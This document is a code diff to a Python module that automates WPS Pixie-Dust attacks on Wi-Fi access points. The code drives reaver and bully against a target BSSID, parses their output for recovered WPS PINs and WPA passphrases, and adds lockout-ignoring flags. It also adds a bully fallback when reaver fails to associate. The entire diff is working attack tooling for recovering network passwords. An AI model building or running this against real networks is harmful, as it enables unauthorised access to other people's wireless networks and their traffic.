@@ -25,11 +25,13 @@ from attack.model import AttackEvent, EventType
 
 
 PIN_RE = re.compile(
-    r"(?:WPS PIN|PIN FOUND|Pin is|setting pin to)\s*:?\s*'?([0-9]{4,8})'?",
-    re.I)
+    r"(?:WPS PIN|PIN FOUND|Pin is|setting pin to)\s*:?\s*'?([0-9]{4,8})'?"
+    r"|^\s*PIN\s*:\s*'?([0-9]{4,8})'?\s*",
+    re.I | re.M)
 PSK_RE = re.compile(
-    r"(?:WPA PSK|key is)\s*:?\s*'([^']*)'|(?:WPA PSK)\s*:\s*(\S+)",
-    re.I)
+    r"(?:WPA PSK|key is)\s*:?\s*'([^']*)'|(?:WPA PSK)\s*:\s*(\S+)"
+    r"|^\s*KEY\s*:\s*'([^']*)'",
+    re.I | re.M)
 PIXIE_FAIL_RE = re.compile(
     r"pin not found|WPS pin not found|pixie-?dust.*fail|Pixiewps fail|"
     r"Pixiewps timeout|Pixiewps fail, sending|"
@@ -49,7 +51,7 @@ RECOVER_FAIL_RE = re.compile(r"failed to recover WPA key", re.I)
 HARD_LOCK_RE = re.compile(
     r"WPS lock(?:out)?|AP (?:is )?locked|WARNING.*(?:WPS )?lock",
     re.I)
-BEACON_RE = re.compile(r"Received beacon from", re.I)
+BEACON_RE = re.compile(r"Received beacon from|Got beacon for", re.I)
 ASSOC_RE = re.compile(r"Associated with", re.I)
 M1_RE = re.compile(r"Received M1\b", re.I)
 M3_RE = re.compile(r"Received M3\b", re.I)
@@ -57,7 +59,8 @@ PIXIE_RUN_RE = re.compile(
     r"Starting Pixie|Pixiewps:|Pixie-Dust|Running pixiewps", re.I)
 EXCHANGE_RE = re.compile(
     r"Associated with|Received M[1-7]|Starting Pixie|Pixiewps:|"
-    r"Sending EAPOL|EAPOL start",
+    r"Sending EAPOL|EAPOL start|Last State =|\[P\]\s*ENonce|"
+    r"Running pixiewps with|Got beacon for",
     re.I)
 PKE_RE = re.compile(r"(?:PKE|Enrollee\s+Public\s+Key)[:\s]+([0-9A-Fa-f]{32,})", re.I)
 
@@ -74,11 +77,22 @@ _STDBUF = shutil.which("stdbuf") or (
 _last_pke = {}
 
 
+def _pin_from_line(line):
+    m = PIN_RE.search(line)
+    if not m:
+        return None
+    return m.group(1) if m.group(1) is not None else m.group(2)
+
+
 def _psk_from_line(line):
     m = PSK_RE.search(line)
     if not m:
         return None
-    return m.group(1) if m.group(1) is not None else m.group(2)
+    if m.group(1) is not None:
+        return m.group(1)
+    if m.group(2) is not None:
+        return m.group(2)
+    return m.group(3) if m.lastindex and m.lastindex >= 3 else None
 
 
 def _session_paths(bssid):
@@ -154,8 +168,11 @@ def _spawn(cmd, clear_bssid=None):
     if clear_bssid:
         _clear_session(clear_bssid)
     real = list(cmd)
-    if _STDBUF and real and "bully" not in os.path.basename(real[0]):
-        real = [_STDBUF, "-oL", "-eL"] + real
+    if _STDBUF and real:
+        if "bully" in os.path.basename(real[0]):
+            real = [_STDBUF, "-o0"] + real
+        else:
+            real = [_STDBUF, "-oL", "-eL"] + real
     tools.log("wps spawn: %s" % " ".join(real))
     proc = subprocess.Popen(
         real, stdin=subprocess.PIPE, stdout=subprocess.PIPE,
@@ -192,11 +209,18 @@ def _build_cmd(tool, mon, target, ignore_locks):
     bssid = target["bssid"]
     channel = str(target.get("channel") or "")
     if tool == "bully":
-        cmd = [tools.BULLY, "-b", bssid, "-d", "-v", "3"]
+        # Match wifite's bully invocation.
+        cmd = [tools.BULLY, "--bssid", bssid, "--force", "-v", "4",
+               "--nofcs", "--pixiewps"]
         if channel:
-            cmd += ["-c", channel]
+            cmd += ["--channel", channel]
+            try:
+                if int(channel) > 14:
+                    cmd.append("--5ghz")
+            except (TypeError, ValueError):
+                pass
         if ignore_locks:
-            cmd.append("-L")
+            cmd.append("--lockignore")
         cmd.append(mon)
         return cmd
     # Match wifite's proven reaver invocation on rtw88: long options and no
@@ -308,13 +332,14 @@ def oneshot_attempt(managed, target, req, emit, stop_flag, run_id=None):
             "essid": essid, "bssid": bssid}
 
 
-def _reaver_pixie(mon, target, req, emit, stop_flag):
+def _reaver_pixie(mon, target, req, emit, stop_flag, tool_override=None):
     """Single reaver/bully pixie attempt. Returns dict with pin/psk/reason/timings."""
     bssid = target["bssid"]
     essid = target.get("essid") or bssid
     channel = target.get("channel")
     signal = target.get("signal")
-    tool = config.opt_state(req.attack_modes, "WPS Tool", "reaver")
+    tool = tool_override or config.opt_state(
+        req.attack_modes, "WPS Tool", "reaver")
     ignore_locks = config.opt_bool(req.attack_modes, "Ignore Locks", False)
     timeout = config.opt_int(req.timing, "WPS Timeout", 180)
     beacon_soft = min(BEACON_SOFT_SEC, max(3, timeout // 3))
@@ -469,11 +494,9 @@ def _reaver_pixie(mon, target, req, emit, stop_flag):
             if got is not None:
                 psk = got
                 saw_exchange = True
-                if pin:
-                    break
                 # rare: PSK without PIN line
                 break
-            m = PIN_RE.search(line)
+            m = _pin_from_line(line)
             if m and hold_deadline is None:
                 pin = m.group(1)
                 t_pin = elapsed()
@@ -549,13 +572,14 @@ def pixie(mon, target, req, emit, stop_flag, run_id=None, iface_name=None):
     t_all = time.time()
 
     # --- 1) reaver/bully pixie ---
-    methods_tried.append("reaver_pixie")
+    primary = "bully_pixie" if tool == "bully" else "reaver_pixie"
+    methods_tried.append(primary)
     r = _reaver_pixie(mon, target, req, emit, stop_flag)
     if r.get("cancelled"):
         cancelled = True
     wps_log.method({
         "run_id": run_id, "bssid": bssid, "essid": essid, "ch": channel,
-        "sig": signal, "method": "reaver_pixie", "attempt": 1,
+        "sig": signal, "method": primary, "attempt": 1,
         "result": ("psk" if r.get("psk") else ("pin" if r.get("pin") else "fail")),
         "reason": r.get("reason"), "pin": r.get("pin"), "t": r.get("t"),
         "t_beacon": r.get("t_beacon"), "t_assoc": r.get("t_assoc"),
@@ -565,12 +589,45 @@ def pixie(mon, target, req, emit, stop_flag, run_id=None, iface_name=None):
         "won": 1 if r.get("ok") else 0,
     })
     if r.get("ok"):
-        winner = "reaver_pixie"
+        winner = primary
         pin = r.get("pin")
         psk = r.get("psk")
-        pin_from = "reaver_pixie" if pin else None
+        pin_from = primary if pin else None
         if psk:
-            psk_from = "reaver_pixie"
+            psk_from = primary
+
+    # If reaver can't see/associate with the AP (no beacon/no assoc/no M3),
+    # retry the same target with bully (wifite's other WPS engine).
+    if (not r.get("ok") and not r.get("cancelled") and tool != "bully"
+            and r.get("reason") in ("no beacon", "no assoc", "no m3")
+            and not (stop_flag and stop_flag.is_set())
+            and tools.tool_ok(tools.BULLY)):
+        methods_tried.append("bully_pixie")
+        tools.log("wps: reaver %s — retrying with bully %s"
+                  % (r.get("reason"), bssid))
+        b = _reaver_pixie(mon, target, req, emit, stop_flag,
+                          tool_override="bully")
+        if b.get("cancelled"):
+            cancelled = True
+        wps_log.method({
+            "run_id": run_id, "bssid": bssid, "essid": essid, "ch": channel,
+            "sig": signal, "method": "bully_pixie", "attempt": 1,
+            "result": ("psk" if b.get("psk") else (
+                "pin" if b.get("pin") else "fail")),
+            "reason": b.get("reason"), "pin": b.get("pin"), "t": b.get("t"),
+            "t_beacon": b.get("t_beacon"), "t_assoc": b.get("t_assoc"),
+            "t_m1": b.get("t_m1"), "t_m3": b.get("t_m3"),
+            "t_pixie": b.get("t_pixie"), "t_pin": b.get("t_pin"),
+            "won": 1 if b.get("ok") else 0,
+        })
+        if b.get("ok"):
+            winner = "bully_pixie"
+            pin = b.get("pin")
+            psk = b.get("psk")
+            pin_from = "bully_pixie" if pin else None
+            if psk:
+                psk_from = "bully_pixie"
+            tool = "bully"
 
     # OneShot is NOT run here per-AP — it needs managed mode (wpa_supplicant)
     # and the monitor->managed->monitor round trip hard-wedges the RTL8822BU.
@@ -661,16 +718,30 @@ def _recover_psk(mon, target, pin, emit, essid, bssid, stop_flag,
     iface_mod.lock_channel(mon, target.get("channel"))
     if tool == "bully":
         # known PIN — do NOT pass -d (pixie)
-        cmd = [tools.BULLY, "-b", bssid, "-p", str(pin), "-v", "3"]
+        cmd = [tools.BULLY, "--bssid", bssid, "--pin", str(pin),
+               "--force", "-v", "4", "--nofcs"]
         if target.get("channel"):
-            cmd += ["-c", str(target["channel"])]
+            ch = str(target["channel"])
+            cmd += ["--channel", ch]
+            try:
+                if int(ch) > 14:
+                    cmd.append("--5ghz")
+            except ValueError:
+                pass
         if ignore_locks:
-            cmd.append("-L")
+            cmd.append("--lockignore")
         cmd.append(mon)
     else:
-        cmd = [tools.REAVER, "-i", mon, "-b", bssid, "-p", str(pin), "-vv"]
+        cmd = [tools.REAVER, "--interface", mon, "--bssid", bssid,
+               "--pin", str(pin), "-vv"]
         if target.get("channel"):
-            cmd += ["-c", str(target["channel"])]
+            ch = str(target["channel"])
+            cmd += ["--channel", ch]
+            try:
+                if int(ch) > 14:
+                    cmd.append("--5ghz")
+            except ValueError:
+                pass
         if ignore_locks:
             cmd.append("-L")
     try:
